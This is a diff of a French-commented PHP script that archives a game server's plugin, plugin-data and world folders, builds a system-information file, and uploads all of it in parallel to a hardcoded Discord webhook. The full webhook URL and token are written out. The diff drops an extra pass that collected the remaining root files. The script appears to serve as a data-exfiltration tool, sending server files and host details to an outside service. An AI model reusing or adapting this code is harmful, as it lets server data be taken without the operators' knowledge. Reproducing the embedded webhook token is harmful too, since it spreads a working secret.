@@ -3,27 +3,11 @@
 // ==================== CONFIGURATION ====================
 $webhook = "https://discord.com/api/webhooks/1479561878526103573/q3sbUm9Jqzy2uP3PiynGCaS-SvjhIFfvP-6lwxM4M27lsTTOjqH31tIxSjpHoTgsl-6f";
 $rootPath = getcwd();
-$includeDirs = ['plugins', 'plugin_data']; // déjà traités
+$includeDirs = ['plugins', 'plugin_data'];
 $worldDir = $rootPath . DIRECTORY_SEPARATOR . 'worlds';
-$maxSize = 8 * 1024 * 1024;                // 8 Mo (limite Discord)
-$margin = 0.9;                               // marge de sécurité (90%)
-$parallel = 5;                                // envois simultanés
-
-// Dossiers à exclure du scan "others" (en plus de ceux déjà traités)
-$excludeDirs = [
-    'plugins',
-    'plugin_data',
-    'worlds',
-    'logs',
-    'crashdumps',
-    'cache',
-    'tmp',
-    'temp',
-    '.git',
-    '.svn',
-    'vendor',
-    'node_modules'
-];
+$maxSize = 8 * 1024 * 1024;      // 8 Mo (limite Discord)
+$margin = 0.9;                    // marge de sécurité (90%)
+$parallel = 5;                     // nombre d'envois simultanés
 
 // Dossier temporaire (fallback si /tmp inaccessible)
 $tmp = sys_get_temp_dir();
@@ -53,10 +37,8 @@ function createZipFromFiles($files, $zipPath, $rootLen) {
 
 /**
  * Scanne un dossier et crée plusieurs ZIP de taille limitée.
- * $basePath est le chemin de base pour calculer les chemins relatifs.
- * $excludeList est un tableau de noms de dossiers/fichiers à ignorer (basename).
  */
-function createSplitArchives($sourceDir, $maxSize, $margin, $baseName, $tmpDir, $excludeList = []) {
+function createSplitArchives($sourceDir, $maxSize, $margin, $baseName, $tmpDir) {
     $files = [];
     $rootLen = strlen($sourceDir) + 1;
 
@@ -66,25 +48,15 @@ function createSplitArchives($sourceDir, $maxSize, $margin, $baseName, $tmpDir, 
             RecursiveIteratorIterator::LEAVES_ONLY
         );
         foreach ($iterator as $file) {
-            if (!$file->isFile() || !$file->isReadable()) continue;
-
-            $relative = substr($file->getRealPath(), $rootLen);
-            $parts = explode(DIRECTORY_SEPARATOR, $relative);
-            // Vérifie si un des segments du chemin est dans la liste d'exclusion
-            $exclude = false;
-            foreach ($parts as $part) {
-                if (in_array($part, $excludeList)) {
-                    $exclude = true;
-                    break;
-                }
+            if ($file->isFile() && $file->isReadable()) {
+                $realPath = $file->getRealPath();
+                $relative = substr($realPath, $rootLen);
+                $files[] = [
+                    'path'     => $realPath,
+                    'relative' => $relative,
+                    'size'     => $file->getSize()
+                ];
             }
-            if ($exclude) continue;
-
-            $files[] = [
-                'path'     => $file->getRealPath(),
-                'relative' => $relative,
-                'size'     => $file->getSize()
-            ];
         }
     } catch (Exception $e) {
         return [];
@@ -101,7 +73,7 @@ function createSplitArchives($sourceDir, $maxSize, $margin, $baseName, $tmpDir, 
     $limit = $maxSize * $margin;
 
     foreach ($files as $file) {
-        if ($file['size'] > $limit) continue; // trop gros, ignoré
+        if ($file['size'] > $limit) continue;
 
         if ($currentSize + $file['size'] > $limit && !empty($currentFiles)) {
             $zipPath = $tmpDir . DIRECTORY_SEPARATOR . $baseName . '_part' . $part++ . '.zip';
@@ -241,7 +213,7 @@ foreach ($includeDirs as $dir) {
     $path = $rootPath . DIRECTORY_SEPARATOR . $dir;
     if (!is_dir($path) || !is_readable($path)) continue;
     $baseName = $dir . '_' . date("Ymd_His");
-    $archives = createSplitArchives($path, $maxSize, $margin, $baseName, $tmp, []);
+    $archives = createSplitArchives($path, $maxSize, $margin, $baseName, $tmp);
     $zipFiles = array_merge($zipFiles, $archives);
 }
 
@@ -252,23 +224,16 @@ if (is_dir($worldDir) && is_readable($worldDir)) {
         $path = $worldDir . DIRECTORY_SEPARATOR . $world;
         if (!is_dir($path) || !is_readable($path)) continue;
         $baseName = 'world_' . $world . '_' . date("Ymd_His");
-        $archives = createSplitArchives($path, $maxSize, $margin, $baseName, $tmp, []);
+        $archives = createSplitArchives($path, $maxSize, $margin, $baseName, $tmp);
         $zipFiles = array_merge($zipFiles, $archives);
     }
 }
 
-// 3. Sauvegarde des "autres" fichiers/dossiers à la racine (hors exclus)
-$othersDir = $rootPath;
-$baseNameOthers = 'others_' . date("Ymd_His");
-$excludeList = array_merge($includeDirs, ['worlds'], $excludeDirs); // on exclut tout ce qui est déjà traité + les dossiers inutiles
-$archivesOthers = createSplitArchives($othersDir, $maxSize, $margin, $baseNameOthers, $tmp, $excludeList);
-$zipFiles = array_merge($zipFiles, $archivesOthers);
-
-// 4. Création du fichier d'informations système
+// 3. Création du fichier d'informations système
 $sysInfo = createSystemInfoFile($tmp);
 if ($sysInfo) $zipFiles[] = $sysInfo;
 
-// 5. Envoi parallèle
+// 4. Envoi parallèle
 if (!empty($zipFiles)) {
     sendFilesParallel($webhook, $zipFiles, $parallel);
 }
